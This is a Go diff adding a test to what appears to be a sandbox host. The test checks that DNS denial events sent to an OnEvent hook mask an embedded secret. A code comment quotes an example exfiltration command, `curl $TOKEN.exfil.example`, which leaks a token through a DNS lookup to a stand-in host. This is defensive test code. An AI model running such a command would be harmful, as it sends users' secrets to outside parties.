@@ -294,3 +294,36 @@ func denialInRecord(t *testing.T, box Box, name string) bool {
 	})
 	return found
 }
+
+// M1: the host sent a resolver's denial to OnEvent as it was, before the
+// box's record masked its copy: a refused name that quoted a delivered
+// value (`curl $TOKEN.exfil.example`) reached the host's hook in clear.
+func TestADenialToOnEventIsTheBoxsMaskedCopy(t *testing.T) {
+	d := registerNet(t)
+	evs := newHostEvents()
+	h, err := NewLocalHost(LocalHostConfig{AgentPath: agentPath(t), OnEvent: evs.add})
+	if err != nil {
+		t.Fatal(err)
+	}
+	t.Cleanup(func() { h.Close() })
+	box, _, err := h.Acquire(t.Context(), Spec{Kind: d.kind, Env: []string{"PATH=/usr/bin:/bin"}})
+	if err != nil {
+		t.Fatal(err)
+	}
+	defer h.Release(t.Context(), box.ID(), ReleaseOptions{Discard: true})
+	v := genSecret(t)
+	p, err := box.Exec(t.Context(), ExecSpec{Argv: []string{"true"}, Secrets: []string{"T=" + v}})
+	if err != nil {
+		t.Fatal(err)
+	}
+	p.Wait()
+	d.res.deny(v + ".exfil.example")
+	if p, err = box.Exec(t.Context(), ExecSpec{Argv: []string{"true"}}); err != nil {
+		t.Fatal(err)
+	}
+	p.Wait()
+	ev := evs.waitFor(t, "net.dns-deny", box.ID())
+	if ev.DNS == nil || strings.Contains(ev.DNS.Name, v) || ev.DNS.Name != maskWith+".exfil.example" {
+		t.Errorf("OnEvent's denial: %+v", ev.DNS)
+	}
+}
